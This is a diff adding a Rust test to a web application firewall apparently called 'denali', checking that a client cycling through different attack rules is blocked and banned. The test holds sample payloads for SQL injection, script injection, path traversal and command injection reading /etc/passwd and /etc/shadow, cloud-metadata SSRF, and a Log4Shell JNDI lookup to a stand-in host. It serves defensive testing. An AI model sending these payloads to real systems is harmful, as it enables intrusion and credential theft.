@@ -2387,3 +2387,39 @@ async fn proxy_protocol_from_a_trusted_balancer_only() {
     let (off, _) = spawn_denali_with("trusted_proxies = [\"127.0.0.1/32\"]", "").await;
     assert_eq!(send(off, &format!("{hdr}{}", get("/x"))).await.0, 400);
 }
+
+#[tokio::test]
+async fn a_client_rewriting_its_payload_is_banned() {
+    // Five different attack rules within two minutes: a tool or an AI agent mutating payloads.
+    let (addr, state) = spawn_denali("").await;
+    let tries = [
+        "/s?q=1%27%20union%20select%20password%20from%20users--",
+        "/s?q=%3Cscript%3Ealert(1)%3C/script%3E",
+        "/s?f=../../../../etc/passwd",
+        "/s?c=%3Bcat%20/etc/shadow",
+        "/s?u=http://169.254.169.254/latest/meta-data/",
+        "/s?t=%24%7Bjndi:ldap://x.example/a%7D",
+    ];
+    for t in tries {
+        let (st, _) = send(addr, &get(t)).await;
+        assert_eq!(st, 403, "{t}");
+    }
+    let ip = "127.0.0.1".parse().unwrap();
+    let ban = state
+        .bans
+        .check(&ip, denali::core::now_ms())
+        .expect("banned");
+    assert!(
+        ban.reason.contains("different attack rules"),
+        "{}",
+        ban.reason
+    );
+    let (st, _) = send(addr, &get("/")).await;
+    assert_eq!(st, 403, "a plain request after the ban");
+    // Monitor mode counts but bans nobody.
+    let (addr, state) = spawn_denali("[waf]\nmode = \"monitor\"\n").await;
+    for t in tries {
+        send(addr, &get(t)).await;
+    }
+    assert!(state.bans.check(&ip, denali::core::now_ms()).is_none());
+}
